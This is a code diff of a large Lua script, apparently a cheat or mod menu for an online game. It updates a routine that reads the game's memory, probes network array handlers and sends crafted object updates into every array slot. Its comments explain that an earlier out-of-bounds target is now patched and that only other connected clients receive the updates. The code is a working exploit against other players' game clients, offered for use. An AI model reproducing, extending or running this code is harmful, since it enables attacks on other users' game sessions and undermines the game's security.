-        local other = index == 4 and 7 or 4
-        if resolve_handler(other) then
-            NETC.watch(other, WATCH_MS)
-        end
-
+        -- Server ArrayHandler<128,50>::ReadUpdate accepts every index < 50;
+        -- the live client has m_numElementsInUse=50 on both lanes. The old
+        -- top-5 index range targeted an OOB that b3889 already rejects; every
+        -- slot is now a legal carrier for the type-5 object. Server
+        -- WriteUpdates resets the sender's dirty flag, so only other clients
+        -- receive these updates.
+        O.log("net: arr%d type5 0..%d use=%d body=%dB", index, MAX_ELEM, use,
+            #TYPE5_BODY)
         NETC.runId = (NETC.runId or 0) + 1
         local runId = NETC.runId
         NETC.busy = true
@@ -60708,13 +60771,11 @@ local NETC = (function()
             local aborted = nil
             local deadline = GetGameTimer() + 20000
 
-            local sampleProfile = sample and { size = sampleSize, fill = 0, body = sample } or nil
-            local profileCount = sampleProfile and 1 or #PROFILES
-            for elem = MAX_ELEM, sendLow, -1 do
+            for elem = 0, MAX_ELEM do
                 if NETC.runId ~= runId then aborted = "stopped" break end
-                for p = 1, profileCount do
+                for p = 1, #PROFILES do
                     if NETC.runId ~= runId then aborted = "stopped" break end
-                    local profile = sampleProfile or PROFILES[p]
+                    local profile = PROFILES[p]
                     local tick = GetGameTimer()
                     if tick > deadline then aborted = "timeout" break end
 
@@ -61102,10 +61163,11 @@ local NETC = (function()
             return out
         end
         local arrOk = type(arr) == "number" and arr ~= 0 and valid(arr)
+        local objStride = index == 7 and 16 or 8
         if arrOk then
             local ptrs = {}
             for i = 0, 2 do
-                local p = read_u64(arr + i * 8)
+                local p = read_u64(arr + i * objStride)
                 ptrs[#ptrs + 1] = string.format("%x", type(p) == "number" and p or 0)
             end
             O.log("net: arr%d ptrs=%s", index, table.concat(ptrs, ","))
@@ -61127,7 +61189,7 @@ local NETC = (function()
                 nonEmpty = nonEmpty + 1
                 if dumped < PROBE_HEX_MAX then
                     dumped = dumped + 1
-                    local obj = arrOk and read_u64(arr + elem * 8) or nil
+                    local obj = arrOk and read_u64(arr + elem * objStride) or nil
                     local bits = -1
                     if sBits then
                         local okB, b = pcall(m.Call, sBits, "i:pi", handler, elem)
@@ -61233,6 +61295,7 @@ local NETC = (function()
                         if not ensure_probe_buffers() then return end
                         local arr = read_u64(handler + HN_ARRAY)
                         local arrOk = type(arr) == "number" and arr ~= 0 and valid(arr)
+                        local objStride = index == 7 and 16 or 8
                         for elem = 0, use - 1 do
                             if not seen[elem] then
                                 local okE, raw = pcall(m.Call, sEmpty, "i:pi", handler, elem)
@@ -61247,7 +61310,7 @@ local NETC = (function()
                                 if okE and not isEmpty then
                                     seen[elem] = true
                                     found = found + 1
-                                    local obj = arrOk and read_u64(arr + elem * 8) or nil
+                                    local obj = arrOk and read_u64(arr + elem * objStride) or nil
                                     local bits = -1
                                     if sBits then
                                         local okB, b = pcall(m.Call, sBits, "i:pi", handler, elem)
@@ -75839,7 +75902,7 @@ end
 -- ---------------------------------------------------------------------------
 -- REMOVE OLD ENTRY POINTS
 -- ---------------------------------------------------------------------------
-local MENU_REV = "2026-12-23-r271"
+local MENU_REV = "2026-12-23-r273"
 
 -- A previous execution of the old loader can leave its category in the shared
 -- Menu table. Match both the literal name and the old nine-tab fingerprint so
